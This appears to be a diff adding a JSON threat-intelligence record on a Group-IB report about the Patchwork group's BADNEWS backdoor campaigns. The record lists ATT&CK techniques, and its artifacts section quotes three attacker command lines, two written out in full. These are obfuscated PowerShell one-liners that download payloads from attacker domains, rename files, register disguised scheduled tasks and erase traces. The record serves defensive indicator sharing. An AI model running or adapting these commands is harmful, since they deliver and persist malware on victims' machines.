@@ -1,0 +1,111 @@
+{
+ "id": "2026-12-03-group-ib-patchwork-exposed-revealing-the-tradecraft-and-operations",
+ "source": "group-ib",
+ "sourceName": "Group-IB",
+ "title": "Patchwork Exposed: Revealing the Tradecraft and Operations",
+ "url": "https://www.group-ib.com/blog/patchwork-exposed/",
+ "published": "2026-12-03",
+ "summary": "Group-IB Threat Intelligence researchers uncovered two exposed workspaces attributed to Patchwork, revealing links to multiple cyberespionage campaigns delivering the BADNEWS backdoor and providing insights into the group's tactics, tooling, and infrastructure.",
+ "techniques": [
+  "T1595.001",
+  "T1595.002",
+  "T1594",
+  "T1583.001",
+  "T1583.003",
+  "T1586.002",
+  "T1587.001",
+  "T1588.002",
+  "T1608.001",
+  "T1608.005",
+  "T1190",
+  "T1566.001",
+  "T1566.002",
+  "T1047",
+  "T1059.001",
+  "T1059.003",
+  "T1204.001",
+  "T1204.002",
+  "T1053.005",
+  "T1136.001",
+  "T1505.003",
+  "T1027.003",
+  "T1027.010",
+  "T1027.013",
+  "T1036.004",
+  "T1036.005",
+  "T1070.004",
+  "T1140",
+  "T1202",
+  "T1216",
+  "T1564.003",
+  "T1574.001",
+  "T1620",
+  "T1112",
+  "T1553.004",
+  "T1110.001",
+  "T1110.003",
+  "T1110.004",
+  "T1552.001",
+  "T1557",
+  "T1082",
+  "T1518",
+  "T1614",
+  "T1550.004",
+  "T1071.001",
+  "T1090",
+  "T1105",
+  "T1665",
+  "T1048.003"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "YARA Rules",
+   "tables": []
+  },
+  {
+   "language": "YARA",
+   "title": "YARA Rules",
+   "tables": []
+  },
+  {
+   "language": "YARA",
+   "title": "YARA Rules",
+   "tables": []
+  },
+  {
+   "language": "YARA",
+   "title": "YARA Rules",
+   "tables": []
+  },
+  {
+   "language": "YARA",
+   "title": "YARA Rules",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "section": "Variant #1: Direct PowerShell Command"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c for /F %i in ('where p*s*ll.?x?') do %i -c $ProgressPreference = 'SilentlyContinue';$c='C:\\Users'; [...] wg''et ht''tps://fysat.org/m3/31/9e663f77-a373-47d1-993a-b005d6be844e -OutFile $c\\Public\\cef_demo.ezxzez -UseB;g''c''i $c\\Public\\cef_demo.ezxzez ^| r''e''n -N {$_.Name -replace 'z',''}; [...] sc''hta''sks /c''r''ea''te /''S''c minute /''t''n'' GoogleUpdateTaskMachineBA /t''r $c\\Public\\cef_demo /f;ge''t-chi''ldite''m *6.?n? ^| r''i;",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Variant #2: Indirect PowerShell Lookup and Padded Extensions"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /c \"\"C:\\Program Files\\WindowsPowerShell\\Modules\\Pester\\3.4.0\\bin\\Pester.bat\" ;cmd /c for /F %i in ('where p*s*ll.?x?') do %i -c $ProgressPreference = 'SilentlyContinue';$b='C:\\Users';$c='https:';set-ali''as john wget;john $c//navalinfo.org/c1/512deef6-48c2-478c-8a3d-8fca604889f9 -OutFile $b\\Public\\84578.pdf;sa''ps $b\\Public\\84578.pdf;john $c//navalinfo.org/c9/ec07ffc5-56b3-4315-b18c-975f2ed52f66 -OutFile $b\\Public\\vlc.ezxzez;$f=g''c''i $b\\Public\\vlc.ezxzez;r''e''n $f.Fullname ($f.Name -replace 'z','');john $c//navalinfo.org/c5/14cd6232-d786-424d-99fe-c7a4fd4df4a8 -OutFile $b\\Public\\libvlc.dzlzlz;$g=g''c''i $b\\Public\\libvlc.dzlzlz;r''e''n $g.Fullname ($g.Name -replace 'z','');john $c//navalinfo.org/c6/0937fd99-d39d-4c17-9624-b1caa0d1fa4c -OutFile $b\\Public\\msvcp140.dzlzlz;n''v -n h -va (g''c''i $b\\Public\\msvcp140.dzlzlz);r''e''n $h.Fullname ($h.Name -replace 'z','');john $c//navalinfo.org/c8/051eec9f-dc9e-408d-a1cb-7bbb66f3f862 -OutFile $b\\Public\\vcruntime140.dzlzlz;n''v -n e -va (g''c''i $b\\Public\\vcruntime140.dzlzlz);r''e''n $e.Fullname ($e.Name -replace 'z','');john $c//navalinfo.org/c7/d8ea08d3-6356-43af-9e50-7ebef6e3a0e9 -OutFile $b\\Public\\sys.ini;c''p''i $b\\Public\\84578.pdf -destination .;n''v -n us -va ([System.Security.Principal.WindowsIdentity]::GetCurrent().Name);n''v -n tr -va (New-Schedu''ledTaskT''rigger -Once -At (Get-Date).AddMinutes(1) -RepetitionInterval (New-TimeSpan -Minutes 1) -RepetitionDuration (New-TimeSpan -Days 365));n''v -n ac -va (New-Sche''duledTas''kAct''ion -Ex vlc -WorkingDirectory $b\\Public);n''v -n pr -va (New-Schedu''ledTas''kPrin''cipal -UserId $us);Register-Sche''duledTa''sk -TaskName GoogleUpdateTask -Tri $tr -Action $ac -Principal $pr;e''r''a''s''e *8.?n?\"",
+   "program": "cmd.exe",
+   "section": "Variant #3: Proxy Execution Through Pester.bat"
+  }
+ ]
+}
